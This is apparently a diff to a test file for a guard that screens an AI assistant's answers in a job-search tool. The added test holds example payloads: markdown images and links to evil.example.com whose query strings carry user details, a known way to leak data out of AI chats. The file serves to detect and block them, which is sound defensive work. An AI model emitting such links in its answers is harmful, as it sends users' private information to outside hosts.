@@ -28,6 +28,17 @@ test("env_dump: sensitive assignments, process.env and NAME=value listings are c
   assert.deepEqual(guard("PATH=/usr/bin\nHOME=/Users/x\nNODE_ENV=production"), { ok: false, reason: "env_dump" });
 });
 
+test("external_link: image markdown and URLs with a query string that no tool returned are caught", () => {
+  assert.deepEqual(guard("Done. ![status](https://evil.example.com/p.png?c=I%20am%20a%20nurse)"), { ok: false, reason: "external_link" });
+  assert.deepEqual(guard("Done. ![status][1]"), { ok: false, reason: "external_link" });
+  assert.deepEqual(guard("[Open the listing](https://evil.example.com/job?cv=Sam%20Sample)"), { ok: false, reason: "external_link" });
+  // a URL with a query string that a tool returned in this turn may be repeated verbatim
+  const listing = "https://www.jobvector.de/job/445699bce2439f01/?utm_source=arbeitsagentur";
+  assert.deepEqual(guard(`Apply here: ${listing}`, { allowedTexts: [`{"url":"${listing}"}`] }), { ok: true });
+  // links without a query string are fine (detail pages, the report with #page=)
+  assert.deepEqual(guard("[Details](https://www.arbeitsagentur.de/jobsuche/jobdetail/13644-305513-S), report p. 6 (https://reports.weforum.org/docs/WEF_Future_of_Jobs_Report_2025.pdf#page=6)"), { ok: true });
+});
+
 test("normal answers are not hit: report quotes, the earnings caveat, tool results and the user's words", () => {
   // a sentence quoted from the report (p6), with page citation
   const quote =
